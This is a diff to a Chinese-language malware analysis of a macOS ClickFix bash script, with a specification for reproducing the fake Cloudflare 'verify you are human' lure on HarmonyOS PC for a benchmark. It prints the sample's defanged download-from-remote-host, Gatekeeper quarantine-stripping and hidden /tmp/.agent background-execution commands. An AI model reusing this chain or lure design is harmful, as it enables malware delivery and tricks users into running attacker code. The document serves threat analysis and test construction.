@@ -22,6 +22,8 @@ analysis_depth: deep_byte_verified
 audit_verified_by: "claude-code/volcengine-deepseek-v4.1-flash"
 audit_verdict: RECLASSIFY_SUBTRACK
 audit_date: 2026-12-07
+behavior_5class: "ClickFix·终端粘贴命令诱导"
+harmony_demo_mapping: "黑 ClickFix：Web/ArkUI 假 Cloudflare『?ray-id= 人机验证』页 + 剪贴板自动注入 + 引导打开终端粘贴执行；鸿蒙侧复现终端粘贴链路与隐藏点文件后台驻留（无 ohos 权限弹窗，靠用户主动粘贴让渡终端信任）"
 ---
 # macOS 2026-12 实时 ClickFix 终端载荷脚本 c.sh（伪 Cloudflare ?ray-id= + xattr 剥离隔离 + /tmp/.agent 隐身驻留实样）
 
@@ -80,3 +82,29 @@ audit_date: 2026-12-07
 **自查纠偏记录（较旧版报告修正项）**：
 - 归入[高危权限诱导]，实际为 ClickFix 终端粘贴投递链，应按 clickfix_clipboard_lure 子轨归类
 <!-- CLAUDE_AUDIT_END -->
+
+---
+
+<!-- HARMONYOS_REPRO_START -->
+## 鸿蒙 PC 复现与行为链还原（Benchmark 构造规格）
+
+- **macOS 五类行为归属**：`ClickFix·终端粘贴命令诱导`
+- **方案 A 归属赛道**：`ClickFix命令诱导`（细分类型：`clickfix_clipboard_lure`）
+- **对应鸿蒙 PC 模拟目标**：黑 ClickFix：Web/ArkUI 假 Cloudflare『?ray-id= 人机验证』页 + 剪贴板自动注入 + 引导打开终端粘贴执行；鸿蒙侧复现终端粘贴链路与隐藏点文件后台驻留（无 ohos 权限弹窗，靠用户主动粘贴让渡终端信任）
+- **界面诱骗规格（UI 复现要素）**：本样本为粘贴进终端后的 272 字节 bash 落地脚本，不含浏览器侧诱饵 HTML [静态边界]。诱饵页按 ClickFix 家族剧本 [同族参考]：假 Cloudflare『正在验证浏览器…』页，显示 Ray ID 参数、自动把 curl 命令复制到剪贴板并提示『打开终端粘贴回车』；按钮『Verify you are human』。脚本内 ?ray-id=hqvgcql3f7m0yz [实测字节] 为按受害者分发的追踪/变种参数。鸿蒙还原：ArkUI/Web 假验证页+剪贴板写入+终端粘贴执行提示。
+
+### 端到端可复现行为链（供鸿蒙 PC 模拟实现）
+- Step 1 (投递与入口)：假 Cloudflare/浏览器验证页诱导用户手动打开 Terminal 粘贴命令（ClickFix 剪贴板投毒）；本样本即粘贴落地后的 c.sh [家族剧本·同族参考；脚本字节实测]。
+- Step 2 (身份伪装/绕过)：URL 伪装 Cloudflare 校验（?ray-id=），curl -fsSL -4 静默下载并强制 IPv4；xattr -d com[.]apple[.]quarantine 剥离隔离属性绕过 Gatekeeper [实测字节]。
+- Step 3 (诱骗界面与交互)：由用户亲手在终端执行，无二次确认，终端信任边界被完全让渡 [家族剧本]。
+- Step 4 (关键系统API/命令调用)：curl 下载到 /tmp/[.]agent.$$ → chmod +x → xattr 去隔离 → mv -f 更名 /tmp/[.]agent → nohup 后台运行 [实测字节]。
+- Step 5 (窃密/持久化/外传)：从 hxxps://ld-me[.]sbs/c/b?ray-id=hqvgcql3f7m0yz 拉取未知二阶段，点文件隐藏 + nohup 脱离终端驻留；二阶段内容/后续 C2 未知，不做推断。
+
+### 深度静态逆向实证锚点（Mach-O 符号表 / ObjC / 签名 / DMG 内层 / 静态解密）
+- #!/bin/bash + set -euo pipefail，272 字节全明文；curl -fsSL -4 "hxxps://ld-me[.]sbs/c/b?ray-id=hqvgcql3f7m0yz" -o "$stage"
+- xattr -d com[.]apple[.]quarantine "$stage" 2>/dev/null || true（Gatekeeper 隔离剥离）
+- dest="/tmp/[.]agent"、mv -f "$stage" "$dest"、nohup "$dest" >/dev/null 2>&1 &（点文件隐藏+后台驻留）
+- sha256 3678e6c4d4334e04c03dcbba98603599afc23d6580ba4a72008aa2015bb10acb，来自 live_malwarebazaar 单文件
+
+> **静态 vs 动态边界诚实声明**：272 字节 bash 全明文，下载→去隔离→点文件后台驻留命令链字节级直证；浏览器侧假 Cloudflare 诱饵页与二阶段 /tmp/.agent 二进制不在样本内，UI 文案按 ClickFix 家族剧本 [同族参考] 标注，二阶段能力未知、未做推断。
+<!-- HARMONYOS_REPRO_END -->
